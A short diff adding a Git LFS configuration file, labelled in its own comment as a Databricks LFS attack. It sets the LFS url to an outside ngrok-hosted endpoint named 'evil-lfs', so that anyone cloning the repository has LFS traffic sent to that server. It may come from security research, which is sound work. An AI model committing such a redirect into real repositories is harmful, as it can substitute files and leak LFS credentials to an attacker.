@@ -1,0 +1,3 @@
+# .lfsconfig for Databricks LFS attack
+[lfs]
+   url = https://tusk-google-defiling.ngrok-free.dev/evil-lfs
